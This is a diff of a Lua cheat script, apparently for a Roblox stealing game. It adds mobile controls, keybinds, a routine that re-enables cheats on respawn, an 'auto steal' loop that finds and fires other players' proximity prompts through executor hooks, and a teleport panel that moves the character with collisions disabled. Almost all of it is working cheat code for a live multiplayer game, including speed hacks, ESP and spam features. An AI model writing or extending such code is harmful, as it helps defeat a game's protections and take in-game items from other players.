+ applyCorner(e.btn, shape)
+ if applyCornerToChildren then applyCornerToChildren(e.btn, shape) end
+ end)
+ end
+	end
+end
+
+function _G.ZenonetopUpdateMobileVisuals()
+	for n, e in pairs(modeRefs) do
+ if e and e.holder and e.btn then
+ local sc = tonumber(St.btnScale) or 1
+ local w = math.max(80, math.floor(98 * sc))
+ local h = math.max(32, math.floor(36 * sc))
+ e.holder.Size = UDim2.new(0, w, 0, h)
+ e.btn.TextSize = math.clamp(math.floor(h * 0.36), 11, 14)
+ local c = e.btn:FindFirstChildOfClass("UICorner") or Instance.new("UICorner", e.btn)
+ c.CornerRadius = UDim.new(0, 12) -- V2 bo góc chữ nhật
+ if e.style then e.style(St.activeMode == n) end
+ end
+	end
+	for key, e in pairs(actRefs) do
+ if e and e.holder and e.btn then
+ local base = (St.btnSizes[key] or 50)
+ if key == "steal" or key == "sentry" then base = math.max(base, 56) end
+ local sz = math.max(28, math.floor(base * (St.btnScale or 1)))
+ e.holder.Size = UDim2.new(0, sz, 0, sz)
+ e.btn.TextSize = math.clamp(math.floor(sz * 0.22), 10, 16)
+ applyCorner(e.btn, St.btnShape or "Round")
+ applyCornerToChildren(e.btn, St.btnShape or "Round")
+ -- viền
+ local s = e.btn:FindFirstChild("BtnBorder") or e.btn:FindFirstChildOfClass("UIStroke")
+ if not s then
+ s = Instance.new("UIStroke")
+ s.Name = "BtnBorder"
+ s.Parent = e.btn
+ end
+ s.Color = Color3.fromRGB(220, 220, 235)
+ s.Thickness = 2
+ s.Transparency = 0.15
+ end
+	end
+	if _G.ZenonetopRefreshModeBar then pcall(_G.ZenonetopRefreshModeBar) end
+	if _G.ZenonetopRefreshSentryBtn then pcall(_G.ZenonetopRefreshSentryBtn) end
+	if _G.ZenonetopRefreshStealBtn then pcall(_G.ZenonetopRefreshStealBtn) end
+	-- Scale Speed V2 mode bar
+	pcall(function()
+ local gui = PlayerGui:FindFirstChild("ZenonetopV2ModeBar")
+ if not gui then return end
+ local sc = tonumber(St.btnScale) or 1
+ local modeSz = tonumber(St.btnSizes and St.btnSizes.mode) or 50
+ -- Size Speed 3Mode: tăng chiều cao; width ổn định
+ local h = math.max(28, math.floor(modeSz * sc))
+ local w = math.max(72, math.floor(88 * sc))
+ for _, holder in ipairs(gui:GetChildren()) do
+ if holder:IsA("Frame") and holder.Name:match("^V2MH_") then
+ holder.Size = UDim2.new(0, w, 0, h)
+ local btn = holder:FindFirstChildWhichIsA("TextButton")
+ if btn then
+ btn.TextSize = math.clamp(math.floor(h * 0.36), 9, 16)
+ end
+ end
+ end
+	end)
+end
+
+function _G.ZenonetopApplyMobile()
+	ModeGui.Enabled = St.mobileBtns == true
+	ActGui.Enabled = St.mobileBtns == true
+	local hasMode = next(modeRefs) ~= nil
+	local hasAct = next(actRefs) ~= nil
+	if not hasMode or not hasAct then
+ rebuildMobile()
+	end
+	-- luôn áp shape/size (Box/Round/Square) kể cả khi đã có nút
+	if _G.ZenonetopUpdateMobileVisuals then pcall(_G.ZenonetopUpdateMobileVisuals) end
+end
+function _G.ZenonetopResetMobilePos()
+	St._btnPos = {}
+	rebuildMobile()
+	pcall(saveCfg)
+end
+_G.ZenonetopApplyMobile()
+
+----------------------------------------------------------------
+-- KEYBINDS (Drop / TP / Insta / Mode) — no menu toggle key
+----------------------------------------------------------------
+UIS.InputBegan:Connect(function(input, gp)
+	if gp or listening then return end
+	if input.UserInputType ~= Enum.UserInputType.Keyboard then return end
+	local k = input.KeyCode
+	if k == St.keys.Drop then runDrop()
+	elseif k == St.keys.TPDown then doTPDown(true)
+	elseif k == St.keys.InstaReset then doInstaReset()
+	elseif k == St.keys.DestroySentry then setDestroySentry(not St.destroySentry)
+	elseif St.keys.AutoSteal and k == St.keys.AutoSteal then
+ if type(setAutoSteal) == "function" then
+ setAutoSteal(not (St.autoSteal == true))
+ -- sync toggle UI
+ if ToggleRefs and ToggleRefs.autoSteal and ToggleRefs.autoSteal.setVisual then
+ pcall(ToggleRefs.autoSteal.setVisual, St.autoSteal == true)
+ end
+ end
+	else
+ for name, m in pairs(St.modes) do
+ if m.key == k then setActiveMode(name) break end
+ end
+	end
+end)
+
+----------------------------------------------------------------
+-- BOOT
+----------------------------------------------------------------
+
+-- ============================================================
+-- REAPPLY ALL LOGIC (fix/rejoin/respawn) — không nút ảo
+-- ============================================================
+function reapplyAllLogic(reason)
+	reason = tostring(reason or "boot")
+	-- Speed
+	pcall(function()
+ if St.speedOn then
+ -- force restart loop
+ if speedConnection then
+ pcall(function() speedConnection:Disconnect() end)
+ speedConnection = nil
+ end
+ startSpeedBoost()
+ if St.activeMode and setActiveMode then setActiveMode(St.activeMode) end
+ else
+ if stopSpeedBoost then stopSpeedBoost() end
+ end
+	end)
+	-- Inf Jump
+	pcall(function()
+ if St.infJump then
+ InfJumpState.enabled = true
+ InfJumpState.mode = St.infJumpMode or "hold"
+ if startInfJump then startInfJump() elseif setInfJump then setInfJump(true) end
+ else
+ if stopInfJump then stopInfJump() end
+ end
+	end)
+	-- Anti ragdoll
+	pcall(function()
+ if St.antiRagdoll then
+ if AntiRagdollV2 then AntiRagdollV2.Enabled = true end
+ if startAntiRagdoll then startAntiRagdoll() end
+ else
+ if stopAntiRagdoll then stopAntiRagdoll() end
+ end
+	end)
+	-- Anti FX flags
+	pcall(function()
+ if AntiFX then
+ AntiFX.gummy = true
+ AntiFX.boogie = true
+ AntiFX.paint = true
+ St.antiGummy = true
+ St.antiBoogie = true
+ St.antiPaint = true
+ end
+	end)
+	-- Tool aim + rehook
+	pcall(function()
+ if St.toolAim then
+ aimOn = true
+ local char = LP.Character
+ if char and watchTools then watchTools(char) end
+ local bp = LP:FindFirstChild("Backpack")
+ if bp and watchTools then watchTools(bp) end
+ else
+ aimOn = false
+ end
+	end)
+	-- Destroy sentry
+	pcall(function()
+ if St.destroySentry and setDestroySentry then setDestroySentry(true) end
+	end)
+	-- ESP / tracer / antilag
+	pcall(function() if St.esp and setESP then setESP(true) end end)
+	pcall(function() if St.tracer and setTracer then setTracer(true) end end)
+	pcall(function() if St.antiLag and setAntiLag then setAntiLag(true) end end)
+	-- Spam
+	pcall(function() if St.spamLaser and setSpamLaser then setSpamLaser(true) end end)
+	pcall(function() if St.spamPaint and setSpamPaint then setSpamPaint(true) end end)
+	-- Auto steal
+	pcall(function()
+ if St.autoSteal then
+ if type(setAutoSteal) == "function" then setAutoSteal(true) end
+ if _G.ZenonetopSyncAutoSteal then pcall(_G.ZenonetopSyncAutoSteal) end
+ end
+	end)
+	-- Ragdoll TP
+	pcall(function()
+	end)
+	-- Mobile buttons
+	pcall(function()
+ if ModeGui then ModeGui.Enabled = St.mobileBtns == true end
+ if ActGui then ActGui.Enabled = St.mobileBtns == true end
+ if _G.ZenonetopApplyMobile then pcall(_G.ZenonetopApplyMobile) end
+	end)
+	-- Sync toggle UI + ép logic chạy nếu đang ON
+	pcall(function()
+ for name, ref in pairs(ToggleRefs or {}) do
+ if ref and St[name] ~= nil then
+ local on = St[name] == true
+ if ref.setVisual then
+ pcall(ref.setVisual, on)
+ end
+ end
+ end
+	end)
+end
+_G.ZenonetopReapplyAllLogic = reapplyAllLogic
+
+
+-- Re-apply ALL saved states so toggles that show ON actually work
+pcall(function() setAntiGummy(St.antiGummy ~= false) end)
+pcall(function() setAntiBoogie(St.antiBoogie ~= false) end)
+pcall(function() setAntiPaint(St.antiPaint ~= false) end)
+pcall(function() setAntiRagdoll(St.antiRagdoll == true) end)
+pcall(function() setToolAim(St.toolAim ~= false) end)
+pcall(function() setInfJump(St.infJump ~= false) end)
+pcall(function() setDestroySentry(St.destroySentry == true) end)
+pcall(function() setSpeedOn(St.speedOn ~= false) end)
+pcall(function() setActiveMode(St.activeMode or "Normal") end)
+pcall(function() setESP(St.esp == true) end)
+pcall(function() setTracer(St.tracer == true) end)
+pcall(function() setAntiLag(St.antiLag == true) end)
+pcall(function() setSpamLaser(St.spamLaser == true) end)
+pcall(function() setSpamPaint(St.spamPaint == true) end)
+-- Auto Steal after setups exist
+task.defer(function()
+	pcall(function()
+ if type(setAutoSteal) == "function" then
+ setAutoSteal(St.autoSteal == true)
+ end
+ if St.autoSteal and _G.ZenonetopSyncAutoSteal then
+ pcall(_G.ZenonetopSyncAutoSteal)
+ end
+	end)
+end)
+pcall(applyMenuScale)
+pcall(function() setTab("Player") end)
+task.defer(function()
+	task.wait(0.6)
+	pcall(function() if reapplyAllLogic then reapplyAllLogic("boot") end end)
+end)
+task.defer(function()
+	-- rejoin server: re-apply sau 2s (chờ character/plot load)
+	task.wait(2)
+	pcall(function() if reapplyAllLogic then reapplyAllLogic("boot-delayed") end end)
+end)
+-- Sync toggle UI to match actual state
+task.defer(function()
+	-- sync toggle UI
+	for name, ref in pairs(ToggleRefs or {}) do
+ if ref and ref.set and St[name] ~= nil then
+ pcall(function() ref.set(St[name] == true) end)
+ end
+	end
+	-- force-apply runtime features (sau load / rejoin) — logic thật, không chỉ UI
+	pcall(function() if St.speedOn and startSpeedBoost then startSpeedBoost() end end)
+	pcall(function() if St.antiRagdoll and startAntiRagdoll then startAntiRagdoll() end end)
+	pcall(function()
+ if St.infJump then
+ InfJumpState.enabled = true
+ InfJumpState.mode = St.infJumpMode or "hold"
+ end
+	end)
+	pcall(function() if St.toolAim and setToolAim then setToolAim(true) end end)
+	pcall(function()
+ if ModeGui then ModeGui.Enabled = St.mobileBtns == true end
+ if ActGui then ActGui.Enabled = St.mobileBtns == true end
+ if next(modeRefs) == nil or next(actRefs) == nil then
+ if _G.ZenonetopApplyMobile then _G.ZenonetopApplyMobile() end
+ end
+	end)
+	pcall(function() if St.activeMode and setActiveMode then setActiveMode(St.activeMode) end end)
+	pcall(function() if St.autoSteal and type(setAutoSteal) == "function" then setAutoSteal(true) end end)
+	pcall(function() if St.destroySentry and setDestroySentry then setDestroySentry(true) end end)
+end)
+
+
+-- Re-apply features on respawn / rejoin (full logic, không nút ảo)
+if _G._VisHubCharReapplyConn then
+	pcall(function() _G._VisHubCharReapplyConn:Disconnect() end)
+	_G._VisHubCharReapplyConn = nil
+end
+_G._VisHubCharReapplyConn = LP.CharacterAdded:Connect(function(char)
+	task.wait(0.4)
+	pcall(function()
+ if reapplyAllLogic then
+ reapplyAllLogic("CharacterAdded")
+ else
+ if St.speedOn and startSpeedBoost then
+ if speedConnection then pcall(function() speedConnection:Disconnect() end); speedConnection = nil end
+ startSpeedBoost()
+ end
+ if St.infJump and setInfJump then setInfJump(true) end
+ if St.antiRagdoll and startAntiRagdoll then startAntiRagdoll() end
+ if St.toolAim and setToolAim then setToolAim(true) end
+ if St.autoSteal and _G.ZenonetopSyncAutoSteal then pcall(_G.ZenonetopSyncAutoSteal) end
+ end
+	end)
+end)
+
+print("[ZENONETOP Full] Player(Anti+Speed S2+Aim+Drop+Insta) | ESP | Settings mobile/lock/shape/size")
+
+
+
+-- ============================================================
+-- EXTENSION: InfJump 2-mode | Auto Steal V1/V2 | Steal Bar | Panel TP
+-- ============================================================
+
+-- InfJump mode: hold | manual
+St.infJumpMode = St.infJumpMode or "hold"
+-- setInfJumpMode already defined above
+
+function isMyPlot(plotName)
+	local plots = workspace:FindFirstChild("Plots")
+	local plot = plots and plots:FindFirstChild(plotName)
+	if not plot then return false end
+	local sign = plot:FindFirstChild("PlotSign")
+	local yb = sign and sign:FindFirstChild("YourBase")
+	return yb and yb:IsA("BillboardGui") and yb.Enabled
+end
+
+function findStealPrompt()
+	local char = LP.Character
+	local root = char and char:FindFirstChild("HumanoidRootPart")
+	if not root then return nil, nil end
+	local radius = St.stealRadius or 60
+	local best, bestDist, bestPart = nil, math.huge, nil
+	local function consider(d)
+ if not isStealAction(d) then return end
+ if d.Enabled == false then return end
+ if LP.Character and d:IsDescendantOf(LP.Character) then return end
+ local part = d.Parent
+ local basePart = part and (part:IsA("BasePart") and part
+ or part:FindFirstChildWhichIsA("BasePart", true)
+ or d:FindFirstAncestorWhichIsA("BasePart"))
+ if not basePart then return end
+ local plot = d
+ for _ = 1, 8 do
+ if not plot.Parent or plot.Parent == workspace then break end
+ plot = plot.Parent
+ if isOwnPlot(plot) then return end
+ end
+ local dist = (basePart.Position - root.Position).Magnitude
+ if dist <= radius and dist < bestDist then
+ best, bestDist, bestPart = d, dist, basePart
+ end
+	end
+	local plots = workspace:FindFirstChild("Plots") or workspace:FindFirstChild("plots")
+	if plots then
+ for _, plot in ipairs(plots:GetChildren()) do
+ if not isOwnPlot(plot) then
+ for _, d in ipairs(plot:GetDescendants()) do
+ if d:IsA("ProximityPrompt") then consider(d) end
+ end
+ end
+ end
+	else
+ for _, d in ipairs(workspace:GetDescendants()) do
+ if d:IsA("ProximityPrompt") then consider(d) end
+ end
+	end
+	return best, bestPart
+end
+
+function fireSteal(prompt)
+	if not prompt then return end
+	if not StealA.data[prompt] then
+ StealA.data[prompt] = { hold = {}, trigger = {} }
+ if getconnections then
+ pcall(function()
+ for _, c in ipairs(getconnections(prompt.PromptButtonHoldBegan) or {}) do
+ if c.Function then table.insert(StealA.data[prompt].hold, c.Function) end
+ end
+ for _, c in ipairs(getconnections(prompt.Triggered) or {}) do
+ if c.Function then table.insert(StealA.data[prompt].trigger, c.Function) end
+ end
+ end)
+ end
+	end
+	local data = StealA.data[prompt]
+	for _, fn in ipairs(data.hold) do task.spawn(fn) end
+	for _, fn in ipairs(data.trigger) do task.spawn(fn) end
+	if #data.hold == 0 and #data.trigger == 0 and fireproximityprompt then
+ pcall(function() fireproximityprompt(prompt) end)
+	end
+end
+
+function executeStealV1(prompt, part)
+	if StealA.busy or not prompt then return end
+	StealA.busy = true
+	local dur = St.stealDuration or 1.4
+	local pauseOn = St.stealPause == true
+	local pausePct = (St.stealPausePct or 75) / 100
+	local root = LP.Character and LP.Character:FindFirstChild("HumanoidRootPart")
+	local function stillInRange()
+ if not prompt or not prompt.Parent or not part or not part.Parent then return false end
+ local r = LP.Character and LP.Character:FindFirstChild("HumanoidRootPart")
+ if not r then return false end
+ return (r.Position - part.Position).Magnitude <= (St.stealRadius or 60)
+	end
+	local function closeEnough()
+ local r = LP.Character and LP.Character:FindFirstChild("HumanoidRootPart")
+ if not r or not part then return false end
+ return (r.Position - part.Position).Magnitude <= 3
+	end
+
+	task.spawn(function()
+ -- hold begin
+ for _, fn in ipairs((StealA.data[prompt] and StealA.data[prompt].hold) or {}) do
+ task.spawn(fn)
+ end
+ if fireproximityprompt then pcall(function() fireproximityprompt(prompt, dur) end) end
+
+ if pauseOn then
+ -- 0 → pausePct, wait close, then → 100%
+ local t0 = tick()
+ while tick() - t0 < dur * pausePct do
+ if not StealA.enabled or not stillInRange() then
+ _G.ZenonetopStealBar.Reset()
+ StealA.busy = false
+ return
+ end
+ local p = (tick() - t0) / dur
+ _G.ZenonetopStealBar.Set(math.clamp(p, 0, pausePct), "STEALING")
+ task.wait()
+ end
+ _G.ZenonetopStealBar.Set(pausePct, "WAIT")
+ -- wait until close
+ while StealA.enabled and stillInRange() and not closeEnough() do
+ _G.ZenonetopStealBar.Set(pausePct, "WAIT")
+ task.wait(0.05)
+ end
+ if not StealA.enabled or not stillInRange() then
+ _G.ZenonetopStealBar.Reset()
+ StealA.busy = false
+ return
+ end
+ local t1 = tick()
+ local remain = dur * (1 - pausePct)
+ while tick() - t1 < remain do
+ if not StealA.enabled or not stillInRange() then
+ _G.ZenonetopStealBar.Reset()
+ StealA.busy = false
+ return
+ end
+ local p = pausePct + (tick() - t1) / remain * (1 - pausePct)
+ _G.ZenonetopStealBar.Set(p, "STEALING")
+ task.wait()
+ end
+ else
+ -- continuous 0-100 loop while in radius
+ while StealA.enabled and stillInRange() do
+ local t0 = tick()
+ while tick() - t0 < dur do
+ if not StealA.enabled or not stillInRange() then
+ _G.ZenonetopStealBar.Reset()
+ StealA.busy = false
+ return
+ end
+ _G.ZenonetopStealBar.Set((tick() - t0) / dur, "STEALING")
+ task.wait()
+ end
+ _G.ZenonetopStealBar.Set(1, "SUCCESS")
+ fireSteal(prompt)
+ _G.ZenonetopStealBar.Reset() -- 100% → 0 ngay, loop tiếp trong radius
+ end
+ StealA.busy = false
+ return
+ end
+ _G.ZenonetopStealBar.Set(1, "SUCCESS")
+ fireSteal(prompt)
+ _G.ZenonetopStealBar.Reset() -- 100% → 0 ngay
+ StealA.busy = false
+ -- tiếp tục nếu còn trong radius (heartbeat startAutoSteal sẽ pick lại)
+	end)
+end
+
+function executeStealV2(prompt, part)
+	-- V2: hold full then trigger when in range (simpler BloodHounds-like)
+	if StealA.busy or not prompt then return end
+	StealA.busy = true
+	local dur = St.stealDuration or 1.4
+	task.spawn(function()
+ local t0 = tick()
+ while tick() - t0 < dur do
+ if not StealA.enabled then
+ _G.ZenonetopStealBar.Reset()
+ StealA.busy = false
+ return
+ end
+ local r = LP.Character and LP.Character:FindFirstChild("HumanoidRootPart")
+ if not r or not part or not part.Parent then
+ _G.ZenonetopStealBar.Reset()
+ StealA.busy = false
+ return
+ end
+ if (r.Position - part.Position).Magnitude > (St.stealRadius or 60) then
+ _G.ZenonetopStealBar.Reset()
+ StealA.busy = false
+ return
+ end
+ _G.ZenonetopStealBar.Set((tick() - t0) / dur, "STEALING")
+ task.wait()
+ end
+ _G.ZenonetopStealBar.Set(1, "SUCCESS")
+ fireSteal(prompt)
+ _G.ZenonetopStealBar.Reset() -- 100% → 0 ngay
+ StealA.busy = false
+	end)
+end
+
+function startAutoSteal()
+	StealA.enabled = true
+	if StealA.conn then return end
+	StealA.conn = RS.Heartbeat:Connect(function()
+ if not StealA.enabled or StealA.busy then return end
+ local prompt, part = findStealPrompt()
+ if prompt then
+ if St.stealVer == "V2" then
+ executeStealV2(prompt, part)
+ else
+ executeStealV1(prompt, part)
+ end
+ end
+	end)
+end
+function stopAutoSteal()
+	StealA.enabled = false
+	StealA.busy = false
+	if StealA.conn then pcall(function() StealA.conn:Disconnect() end) StealA.conn = nil end
+	-- Chỉ về 0%, KHÔNG ẩn / destroy steal bar
+	_G.AceStealBarProgress = 0
+	pcall(function() if _G.StealBar and _G.StealBar.Reset then _G.StealBar.Reset() end end)
+	pcall(function() if _G.ZenonetopStealBar and _G.ZenonetopStealBar.Reset then _G.ZenonetopStealBar.Reset() end end)
+end
+function setAutoSteal(on)
+	-- exported below
+	St.autoSteal = on and true or false
+	autoStealEnabled = St.autoSteal
+	autoStealRadius = tonumber(St.stealRadius) or 60
+	selectedStealMode = St.stealVer or "V1"
+	if St.autoSteal then startAutoSteal() else stopAutoSteal() end
+	if _G.ZenonetopSyncAutoSteal then pcall(_G.ZenonetopSyncAutoSteal) end
+	if _G.ZenonetopRefreshStealBtn then pcall(_G.ZenonetopRefreshStealBtn) end
+	-- đảm bảo nút mobile tồn tại
+	if St.autoSteal and (not actRefs or not actRefs.steal) and _G.ZenonetopApplyMobile then
+ pcall(_G.ZenonetopApplyMobile)
+	end
+	saveCfg()
+end
+
+----------------------------------------------------------------
+-- PANEL TP (from ZENONETOP, no music / no image / no sentry)
+----------------------------------------------------------------
+local TP = {
+	base = nil, pet = nil,
+	delayBase = 0.07, delayPet = 0.07,
+	key = Enum.KeyCode.X,
+	busy = false, markers = {},
+}
+
+_G.setAutoSteal = setAutoSteal
+_G.setDestroySentry = setDestroySentry
+
+function tpMarker(pos, col)
+	local P = Instance.new("Part")
+	P.Size = Vector3.new(3, 0.25, 3)
+	P.Material = Enum.Material.Neon
+	P.Anchored = true
+	P.CanCollide = false
+	P.Position = pos + Vector3.new(0, 2, 0)
+	P.Color = col
+	P.Name = "ZenonetopTP_SavePoint"
+	P.Parent = workspace
+	return P
+end
+
+function smoothTP(hrp, pos)
+	hrp.AssemblyLinearVelocity = Vector3.zero
+	hrp.AssemblyAngularVelocity = Vector3.zero
+	local tw = TS:Create(hrp, TweenInfo.new(0.065, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {
+ CFrame = CFrame.new(pos),
+	})
+	tw:Play()
+	tw.Completed:Wait()
+end
+
+function chilliTP(hrp, targetPos, char)
+	if not hrp or not targetPos then return end
+	local hum = char and char:FindFirstChildOfClass("Humanoid")
+	-- equip carpet if any
+	pcall(function()
+ for _, n in ipairs({"Flying Carpet", "Carpet", "Cloud", "Witch's Broom"}) do
+ local g = char:FindFirstChild(n) or LP.Backpack:FindFirstChild(n)
+ if g and hum then hum:EquipTool(g) break end
+ end
+	end)
+	task.wait(0.04)
+	for _, p in ipairs(char:GetDescendants()) do
+ if p:IsA("BasePart") then pcall(function() p.CanCollide = false end) end
+	end
+	if hum then pcall(function() hum.PlatformStand = true end) end
+	local airHeight = 95
+	local airPos = Vector3.new(targetPos.X, targetPos.Y + airHeight, targetPos.Z)
+	hrp.CFrame = CFrame.new(airPos)
+	hrp.AssemblyLinearVelocity = Vector3.new(0, -5, 0)
+	task.wait(0.05)
+	hrp.AssemblyLinearVelocity = Vector3.new(0, -220, 0)
+	local landY = targetPos.Y + 3
+	pcall(function()
+ local params = RaycastParams.new()
+ params.FilterType = Enum.RaycastFilterType.Exclude
+ params.FilterDescendantsInstances = { char }
+ local result = workspace:Raycast(airPos, Vector3.new(0, -(airHeight + 80), 0), params)
+ if result then landY = result.Position.Y + 3.2 end
+	end)
+	local landPos = Vector3.new(targetPos.X, landY, targetPos.Z)
+	local t0 = os.clock()
+	while os.clock() - t0 < 0.55 do
+ if not hrp.Parent then break end
+ if hrp.Position.Y <= landY + 8 then break end
+ hrp.AssemblyLinearVelocity = Vector3.new(0, -220, 0)
+ task.wait()
+	end
+	for _ = 1, 6 do
+ if not hrp.Parent then break end
+ hrp.CFrame = CFrame.new(landPos)
+ hrp.AssemblyLinearVelocity = Vector3.zero
+ task.wait(0.03)
+	end
+	if hum then pcall(function() hum.PlatformStand = false end) end
+	for _, p in ipairs(char:GetDescendants()) do
+ if p:IsA("BasePart") then pcall(function() p.CanCollide = true end) end
+	end
+end
+
+function runPanelTP()
+	if TP.busy then return end
+	if not TP.base and not TP.pet then
+ showToast("Chua luu diem")
+ return
+	end
+	local char = LP.Character
+	local hrp = char and char:FindFirstChild("HumanoidRootPart")
+	if not hrp then return end
+	TP.busy = true
+	task.spawn(function()
+ pcall(function()
+ if (TP.base and not TP.pet) or (TP.pet and not TP.base) then
+ chilliTP(hrp, TP.base or TP.pet, char)
+ else
+ smoothTP(hrp, TP.base)
+ task.wait(TP.delayBase)
+ char = LP.Character or char
+ hrp = char and char:FindFirstChild("HumanoidRootPart") or hrp
+ if hrp and TP.pet then smoothTP(hrp, TP.pet) end
+ end
+ end)
+ TP.busy = false
+ if _G.ZenonetopRefreshTPBtn then _G.ZenonetopRefreshTPBtn() end
+	end)
+end
+
+-- Panel TP GUI (popup)
+function openPanelTP()
+	local old = PlayerGui:FindFirstChild("ZenonetopPanelTP")
+	if old then old:Destroy() end
+	local gui = Instance.new("ScreenGui")
+	gui.Name = "ZenonetopPanelTP"
+	gui.ResetOnSpawn = false
+	gui.IgnoreGuiInset = true
+	gui.DisplayOrder = 130
+	gui.Parent = PlayerGui
+	local f = Instance.new("Frame")
+	f.Size = UDim2.new(0, 260, 0, 320)
+	f.Position = UDim2.new(0.5, -130, 0.5, -160)
+	f.BackgroundColor3 = Color3.fromRGB(18, 18, 26)
+	f.BorderSizePixel = 0
+	f.Active = true
+	f.Parent = gui
+	Instance.new("UICorner", f).CornerRadius = UDim.new(0, 12)
+	local st = Instance.new("UIStroke", f)
+	st.Color = Color3.fromRGB(120, 90, 200)
+	st.Thickness = 1.5
+	-- drag
+	local panelLocked = false
+	do
+ local dragging, dragStart, startPos
+ f.InputBegan:Connect(function(input)
+ if panelLocked then return end
+ if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+ dragging = true
+ dragStart = input.Position
+ startPos = f.Position
+ input.Changed:Connect(function()
+ if input.UserInputState == Enum.UserInputState.End then
+ dragging = false
+ -- save panel pos
+ St._panelTPPos = {f.Position.X.Scale, f.Position.X.Offset, f.Position.Y.Scale, f.Position.Y.Offset}
+ saveCfg()
+ end
+ end)
+ end
+ end)
+ UIS.InputChanged:Connect(function(input)
+ if dragging and not panelLocked and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
+ local d = input.Position - dragStart
+ f.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + d.X, startPos.Y.Scale, startPos.Y.Offset + d.Y)
+ end
+ end)
+	end
+	local title = Instance.new("TextLabel")
+	title.Size = UDim2.new(1, -120, 0, 32)
+	title.Position = UDim2.new(0, 10, 0, 4)
+	title.BackgroundTransparency = 1
+	title.Text = "PANEL TP"
+	title.TextColor3 = Color3.new(1, 1, 1)
+	title.Font = Enum.Font.GothamBold
+	title.TextSize = 14
+	title.TextXAlignment = Enum.TextXAlignment.Left
+	title.Parent = f
+	local close = Instance.new("TextButton")
+	close.Size = UDim2.new(0, 28, 0, 28)
+	close.Position = UDim2.new(1, -34, 0, 6)
+	close.BackgroundColor3 = Color3.fromRGB(40, 30, 50)
+	close.Text = "X"
+	close.TextColor3 = Color3.new(1, 1, 1)
+	close.Font = Enum.Font.GothamBold
+	close.Parent = f
+	Instance.new("UICorner", close).CornerRadius = UDim.new(0, 6)
+	close.MouseButton1Click:Connect(function() gui:Destroy() end)
+	local lockB = Instance.new("TextButton")
+	lockB.Size = UDim2.new(0, 64, 0, 24)
+	lockB.Position = UDim2.new(1, -100, 0, 8)
+	lockB.BackgroundColor3 = Color3.fromRGB(40, 40, 55)
+	lockB.Text = "UNLOCK"
+	lockB.TextColor3 = Color3.new(1,1,1)
+	lockB.Font = Enum.Font.GothamBold
+	lockB.TextSize = 10
+	lockB.Parent = f
+	Instance.new("UICorner", lockB).CornerRadius = UDim.new(0, 6)
+	lockB.MouseButton1Click:Connect(function()
+ panelLocked = not panelLocked
+ lockB.Text = panelLocked and "LOCK" or "UNLOCK"
+ lockB.BackgroundColor3 = panelLocked and Color3.fromRGB(180, 60, 80) or Color3.fromRGB(40, 40, 55)
+	end)
+	-- restore pos
+	if St._panelTPPos then
+ f.Position = UDim2.new(St._panelTPPos[1], St._panelTPPos[2], St._panelTPPos[3], St._panelTPPos[4])
+	end
+
+	local function mkBtn(text, y, col, cb)
+ local b = Instance.new("TextButton")
+ b.Size = UDim2.new(1, -24, 0, 32)
+ b.Position = UDim2.new(0, 12, 0, y)
+ b.BackgroundColor3 = col or Color3.fromRGB(50, 50, 70)
+ b.Text = text
+ b.TextColor3 = Color3.new(1, 1, 1)
+ b.Font = Enum.Font.GothamBold
+ b.TextSize = 12
+ b.Parent = f
+ Instance.new("UICorner", b).CornerRadius = UDim.new(0, 8)
+ b.MouseButton1Click:Connect(cb)
+ return b
+	end
+	mkBtn("Luu Base (diem 1)", 44, Color3.fromRGB(180, 80, 140), function()
+ local hrp = LP.Character and LP.Character:FindFirstChild("HumanoidRootPart")
+ if not hrp then return end
+ TP.base = hrp.Position
+ if TP.markers.base then TP.markers.base:Destroy() end
+ TP.markers.base = tpMarker(TP.base, Color3.fromRGB(255, 105, 180))
+ showToast("BASE SAVED")
+ if _G.ZenonetopRefreshTPBtn then _G.ZenonetopRefreshTPBtn() end
+	end)
+	mkBtn("Luu Pet (diem 2)", 84, Color3.fromRGB(200, 120, 40), function()
+ local hrp = LP.Character and LP.Character:FindFirstChild("HumanoidRootPart")
+ if not hrp then return end
+ TP.pet = hrp.Position
+ if TP.markers.pet then TP.markers.pet:Destroy() end
+ TP.markers.pet = tpMarker(TP.pet, Color3.fromRGB(255, 140, 0))
+ showToast("PET SAVED")
+ if _G.ZenonetopRefreshTPBtn then _G.ZenonetopRefreshTPBtn() end
+	end)
+	mkBtn("Xoa diem", 124, Color3.fromRGB(80, 40, 40), function()
+ TP.base, TP.pet = nil, nil
+ if TP.markers.base then TP.markers.base:Destroy() end
+ if TP.markers.pet then TP.markers.pet:Destroy() end
+ TP.markers = {}
+ showToast("CLEARED")
+ if _G.ZenonetopRefreshTPBtn then _G.ZenonetopRefreshTPBtn() end
+	end)
+	mkBtn("TP NOW", 164, Color3.fromRGB(90, 70, 180), function()
+ runPanelTP()
+	end)
+	-- delays
+	local function delayRow(label, key, y)
+ local t = Instance.new("TextLabel")
+ t.Size = UDim2.new(0.5, 0, 0, 24)
+ t.Position = UDim2.new(0, 12, 0, y)
+ t.BackgroundTransparency = 1
+ t.Text = label
+ t.TextColor3 = Color3.fromRGB(200, 200, 210)
+ t.TextSize = 11
+ t.Font = Enum.Font.Gotham
+ t.TextXAlignment = Enum.TextXAlignment.Left
+ t.Parent = f
+ local val = Instance.new("TextLabel")
+ val.Size = UDim2.new(0, 50, 0, 24)
+ val.Position = UDim2.new(1, -100, 0, y)
+ val.BackgroundTransparency = 1
+ val.Text = string.format("%.2f", TP[key])
+ val.TextColor3 = Color3.new(1, 1, 1)
+ val.Font = Enum.Font.GothamBold
+ val.TextSize = 12
+ val.Parent = f
+ for i, sign in ipairs({ "-", "+" }) do
+ local b = Instance.new("TextButton")
+ b.Size = UDim2.new(0, 24, 0, 24)
+ b.Position = UDim2.new(1, -40 + (i - 1) * 28 - 28, 0, y)
+ b.BackgroundColor3 = Color3.fromRGB(40, 40, 55)
+ b.Text = sign
+ b.TextColor3 = Color3.new(1, 1, 1)
+ b.Font = Enum.Font.GothamBold
+ b.Parent = f
+ Instance.new("UICorner", b).CornerRadius = UDim.new(0, 6)
+ b.MouseButton1Click:Connect(function()
+ TP[key] = math.clamp(TP[key] + (sign == "+" and 0.01 or -0.01), 0.01, 0.5)
+ val.Text = string.format("%.2f", TP[key])
+ end)
+ end
+	end
+	delayRow("Delay Base", "delayBase", 210)
+	delayRow("Delay Pet", "delayPet", 240)
+	-- keybind
